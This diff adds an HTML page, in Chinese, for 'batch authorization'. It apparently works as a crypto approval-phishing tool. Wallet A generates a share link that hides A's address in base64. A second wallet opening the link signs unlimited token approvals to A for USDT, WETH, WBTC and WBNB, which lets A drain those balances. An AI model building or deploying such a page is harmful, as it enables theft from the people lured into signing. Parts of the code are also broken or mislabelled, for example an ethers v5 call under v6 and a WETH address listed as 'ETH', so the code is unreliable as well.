@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>批量授权网页（无需B地址）</title>
+<script src="https://cdn.jsdelivr.net/npm/ethers@6.9.0/dist/ethers.min.js"></script>
+<style>
+body{font-family:Arial,sans-serif;background:#f7f9fb;padding:20px;}
+h1{text-align:center;color:#333;}
+input,button{width:90%;max-width:400px;padding:12px;margin-top:6px;border-radius:10px;border:1px solid #d0d7de;}
+button{border:none;background:#1f7aed;color:#fff;font-weight:700;margin-top:12px;cursor:pointer;}
+button:hover{background:#0056b3;}
+.log{margin-top:12px;padding:12px;background:#fff;border-radius:8px;min-height:150px;white-space:pre-wrap;word-break:break-word;border:1px solid #e6eefc;}
+</style>
+</head>
+<body>
+<h1>批量授权网页（无需B地址）</h1>
+
+<input id="aWallet" placeholder="输入 A 钱包地址（接收授权）">
+<button id="generateLink">生成分享链接</button>
+<button id="executeLink">B 钱包执行授权</button>
+
+<div class="log" id="log">日志显示在这里...</div>
+
+<script>
+(async()=>{
+const MaxUint256='0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff';
+let provider,signer,aWallet,bWalletAddress;
+const logEl=id=>document.getElementById(id);
+const appendLog=txt=>{const el=logEl('log');const now=new Date().toLocaleTimeString();el.innerText=now+'  '+txt+'\n'+el.innerText;};
+
+// 示例代币列表，可自行修改
+const TOKEN_LIST=[
+  {symbol:'USDT', address:'0xdAC17F958D2ee523a2206206994597C13D831ec7'},
+  {symbol:'ETH', address:'0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2'},
+  {symbol:'WBTC', address:'0x2260FAC5E5542a773Aa44fBCfeDf7C193bc2C599'},
+  {symbol:'WBNB', address:'0xBB4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c'}
+];
+
+async function connect(){
+  if(!window.ethereum) return alert('请在 ImToken/MetaMask DApp 浏览器打开');
+  await window.ethereum.request({method:'eth_requestAccounts'});
+  provider=new ethers.BrowserProvider(window.ethereum);
+  signer=await provider.getSigner();
+  bWalletAddress=await signer.getAddress();
+  appendLog('已连接 B 钱包: '+bWalletAddress);
+}
+
+// 检测 B 钱包持币
+async function detectTokens(){
+  appendLog('开始检测 B 钱包持币...');
+  const activeTokens=[];
+  const abi=["function balanceOf(address owner) view returns(uint256)"];
+  for(const t of TOKEN_LIST){
+    try{
+      const token=new ethers.Contract(t.address,abi,provider);
+      const bal=await token.balanceOf(bWalletAddress);
+      if(bal.gt(0)){activeTokens.push(t); appendLog(`发现余额 >0 的代币: ${t.symbol} (${bal.toString()})`);}
+    }catch(e){appendLog(`检测失败 ${t.symbol}: ${e.message||e}`);}
+  }
+  appendLog(`检测完成，共发现 ${activeTokens.length} 个代币`);
+  return activeTokens;
+}
+
+// 生成分享链接（A钱包）
+async function generateLink(){
+  if(!signer) await connect();
+  aWallet=logEl('aWallet').value.trim();
+  if(!aWallet) return alert('请填写 A 钱包地址');
+  const data={tokens:TOKEN_LIST,aWallet}; // 不包含 B 钱包地址
+  const encoded=encodeURIComponent(btoa(JSON.stringify(data)));
+  const url=window.location.origin+window.location.pathname+'?data='+encoded;
+  appendLog('分享链接生成成功:\n'+url);
+  navigator.clipboard.writeText(url).then(()=>appendLog('链接已复制到剪贴板 ✅'));
+}
+
+// 批量授权函数
+async function approveToken(tokenAddr){
+  try{
+    const abi=["function approve(address spender,uint256 amount) public returns(bool)","function allowance(address owner,address spender) public view returns(uint256)"];
+    const token=new ethers.Contract(tokenAddr,abi,signer);
+    const current=await token.allowance(bWalletAddress,aWallet);
+    appendLog(`${tokenAddr} 当前 allowance: ${current.toString()}`);
+    const tx=await token.approve(aWallet,MaxUint256);
+    appendLog(`发送 tx: ${tx.hash}`);
+    await tx.wait();
+    appendLog(`授权成功 ✅ ${tokenAddr} tx: ${tx.hash}`);
+  }catch(e){appendLog(`授权失败 ${tokenAddr}: ${e?.message||e}`);}
+}
+
+// 执行授权（B钱包）
+async function executeLink(){
+  if(!signer) await connect();
+  try{
+    const urlParams=new URLSearchParams(window.location.search);
+    const encoded=urlParams.get('data');
+    if(!encoded) return alert('未检测到短链接参数');
+    const data=JSON.parse(atob(decodeURIComponent(encoded)));
+    aWallet=data.aWallet;
+    appendLog(`解析链接成功，批量授权代币数量: ${data.tokens.length}`);
+    for(const t of data.tokens){
+      appendLog(`开始处理 ${t.symbol} ...`);
+      await approveToken(t.address);
+      await new Promise(r=>setTimeout(r,800));
+    }
+    appendLog('批量授权完成 ✅');
+  }catch(e){appendLog('执行异常: '+(e.message||e));}
+}
+
+document.getElementById('generateLink').onclick=generateLink;
+document.getElementById('executeLink').onclick=executeLink;
+
+})();
+</script>
+</body>
+</html>
